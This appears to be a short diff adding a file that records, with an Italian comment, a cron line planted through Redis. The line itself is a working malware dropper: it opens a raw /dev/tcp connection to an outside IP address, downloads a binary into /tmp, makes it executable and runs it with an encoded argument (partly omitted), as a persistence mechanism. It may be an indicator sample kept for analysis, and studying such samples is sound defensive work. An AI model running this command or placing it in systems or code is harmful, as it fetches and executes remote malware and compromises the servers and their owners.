@@ -1,0 +1,3 @@
+# Riga cron scritta tramite Redis (con `\n` letterali); l'argomento lungo finale è stato omesso
+
+* * * * * if ! ps | grep -v grep | grep -q 6j36TlY32k;then exec 6<>/dev/tcp/124.156.219.53/6550 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/6j36TlY32k;fi && chmod +x /tmp/6j36TlY32k && /tmp/6j36TlY32k hKc2cKheolvdTJGQUMJbo1W+dDWz6f20LHKwWLpZ…(argomento omesso)
